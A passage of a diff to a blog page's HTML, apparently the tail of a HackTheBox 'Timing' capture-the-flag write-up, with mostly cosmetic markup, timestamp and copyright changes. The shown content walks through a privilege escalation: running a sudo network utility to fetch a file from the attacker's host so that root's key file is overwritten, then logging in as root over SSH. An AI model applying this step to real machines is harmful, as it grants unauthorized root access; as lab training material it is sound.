+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>aaron@timing:~$<span class="w"> </span>sudo<span class="w"> </span>/usr/bin/netutils
+netutils<span class="w"> </span>v0.1
+Select<span class="w"> </span>one<span class="w"> </span>option:
+<span class="o">[</span><span class="m">0</span><span class="o">]</span><span class="w"> </span>FTP
+<span class="o">[</span><span class="m">1</span><span class="o">]</span><span class="w"> </span>HTTP
+<span class="o">[</span><span class="m">2</span><span class="o">]</span><span class="w"> </span>Quit
+Input<span class="w"> </span>&gt;&gt;<span class="w"> </span><span class="m">1</span>
+Enter<span class="w"> </span>Url:<span class="w"> </span>http://&lt;yourip&gt;/muesli
 </code></pre></div></div></div>
 <p>The root file will be overwritten and you can sign in as root via SSH with your generated private key.</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>ssh root@10.10.11.135 -i ./id_rsa
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>ssh<span class="w"> </span>root@10.10.11.135<span class="w"> </span>-i<span class="w"> </span>./id_rsa
 </code></pre></div></div></div>
                     <div class="article-meta">
                         <section class="article-share-section">
@@ -612,12 +612,12 @@ Enter Url: http://&lt;yourip&gt;/muesli
                             </span>
                         </section>
                         <section class="article-meta-section">
-                            <span style="margin-right:1em;"><strong><i class="fas fa-fw fa-calendar-alt" aria-hidden="true"></i> Published:</strong> <time datetime="2022-06-05 16:00:00">June 05, 2022</time></span>
+                            <span style="margin-right:1em;"><strong><i class="fas fa-fw fa-calendar-alt" aria-hidden="true"></i> Published:</strong> <time datetime="2022-06-05 12:00:00-04:00">June 05, 2022</time></span>
                     
                         </section> 
                         <section class="article-meta-section">
                             
-                            <span><strong><i class="fas fa-fw fa-calendar-alt" aria-hidden="true"></i> Last Updated:</strong> <time datetime="2022-06-05 16:00:00">June 05, 2022</time></span>
+                            <span><strong><i class="fas fa-fw fa-calendar-alt" aria-hidden="true"></i> Last Updated:</strong> <time datetime="2022-06-05 12:00:00-04:00">June 05, 2022</time></span>
                         </section>
                     </div>
                 </article>
@@ -630,7 +630,7 @@ Enter Url: http://&lt;yourip&gt;/muesli
     <!--<li><a href="/feed.xml"><i class="fas fa-fw fa-rss-square" aria-hidden="true"></i> Feed</a></li>-->
     <li><a href="https://twitter.com/cybercereals" rel="nofollow noopener noreferrer"><i class="fab fa-fw fa-twitter" aria-hidden="true"></i> Twitter</a></li>
 </ul>
-<div class="copyright-notice">© 2021 secoats</div>
+<div class="copyright-notice">© 2021-2026 secoats</div>
                     </div>
                 </footer>
             </div>
